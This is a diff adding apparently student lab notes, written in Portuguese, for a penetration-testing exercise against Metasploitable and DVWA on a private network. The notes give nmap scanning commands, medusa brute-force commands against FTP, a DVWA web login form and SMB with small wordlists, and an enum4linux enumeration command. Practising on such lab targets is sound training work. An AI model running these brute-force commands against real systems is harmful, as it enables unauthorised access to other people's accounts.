@@ -1,0 +1,26 @@
+Mapeamento
+- nmap -sn 192.168.1.0/24
+- nmap -sV 192.168.1.x -p 21,22,23,24,80,445,3389
+
+Brute Force:
+	FTP:
+	 - echo -e 'teste\nprofessor\naluno\nadmin\nmsfadmin\nuser' > prouser.txt
+	 - echo -e '123456\nsenha123\npassword\nmsfadmin\n135790\n246810' > projpass.txt
+	 - medusa -h 192.168.1.x -U prouser.txt -P projpass.txt -t 3
+	
+	Web:
+	 - Acessar: http://192.168.1.x/dvwa/login.php/
+	 - echo -e 'teste\nadmin\nmsfadmin' > userweb.txt
+	 - echo -e '123456\nsenha123\npassword\nmsfadmin' > passweb.txt 
+	 - medusa -h 192.168.1.x -U userweb.txt -P passweb.txt -M http \
+	-m PAGE:'/dvwa/login.php/' \
+	-m FORM:'username=USER^&password=PASS^&Login=Login' \
+	-m 'FAIL=Login failed'
+
+	Enumeração:
+	 - enum4linux -a 192.168.1.x | tee en4l.txt
+
+	SMB:
+	 - echo -e 'teste\nprofessor\naluno\nadmin\nmsfadmin\nuser' > prouser.txt
+	 - echo -e '123456\nsenha123\npassword\nmsfadmin\n135790\n246810' > projpass.txt
+	 - medusa -h 192.168.1.x -U prouser.txt -P projpass.txt -M smbnt -t 2 -T 50
